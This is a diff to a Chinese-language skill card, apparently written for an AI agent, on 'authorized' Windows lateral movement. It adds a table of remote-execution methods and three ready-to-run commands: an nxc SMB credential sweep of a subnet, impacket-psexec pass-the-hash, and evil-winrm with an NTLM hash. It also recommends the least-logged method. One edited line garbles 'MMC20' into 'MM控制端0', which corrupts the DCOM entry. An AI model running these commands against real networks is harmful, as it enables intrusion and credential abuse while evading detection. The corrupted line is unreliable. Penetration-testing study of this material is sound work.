@@ -7,6 +7,7 @@ description: "内网横向移动(授权)：凭据复用 + 远程执行 + 隧道�
 
 > 归档卡：原目录 `/root/.hermes/skills/security/lateral-movement`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/lateral-movement/…')`，不要相对 `references/legacy/` 解析。
 
+
 # 横向移动（内网 / 授权）
 
 前提：一组可用凭据 + 一个立足点。先画可达性（端口/网段/域结构），再挑执行方式，**每一跳都留痕**。
@@ -24,10 +25,23 @@ description: "内网横向移动(授权)：凭据复用 + 远程执行 + 隧道�
 | SMB 服务执行 | 445 | 7045 服务创建 | PsExec、impacket smbexec、`sc.exe create` |
 | WMI | 135/445 | WMI-Activity 日志 | `wmic /node: process call create`、impacket wmiexec |
 | WinRM | 5985/5986 | WSMan 日志 | `Enter-PSSession`、evil-winrm |
-| DCOM | 135 | MMC20/Mmc 进程 | impacket dcomexec（MMC20.Application）|
+| DCOM | 135 | MM控制端0/Mmc 进程 | impacket dcomexec（MM控制端0.Application）|
 | 计划任务 | 任务服务 | 4698 | `schtasks /create /s` |
 | RDP | 3389 | 4624 type 10 | xfreerdp；会话劫持 |
 | 共享落地 | 445 | 文件读写 | `\\host\C$` + 服务/计划任务拉起 |
+
+### 先跑这三条（不需要落任何工具）
+
+```bash
+# 1) 探活 + 凭据是否有效 + 能读哪些共享（一网段一把梭）
+nxc smb 10.0.0.0/24 -u user -p 'PASS' --shares --continue-on-success
+# 2) 只有 NTLM hash 没有明文：PTH 远程执行
+impacket-psexec -hashes :NTHASH DOMAIN/user@10.0.0.5
+# 3) 5985 开着就走 WinRM（比 psexec 安静，服务日志少）
+evil-winrm -i 10.0.0.5 -u user -H NTHASH
+```
+
+命中后按上表挑「噪声最低」的方式执行。批量、降噪、凭据导出细节 → `smb-lateral-movement`（249 行）+ `credential-harvest`。
 
 ## 2. 凭据复用
 
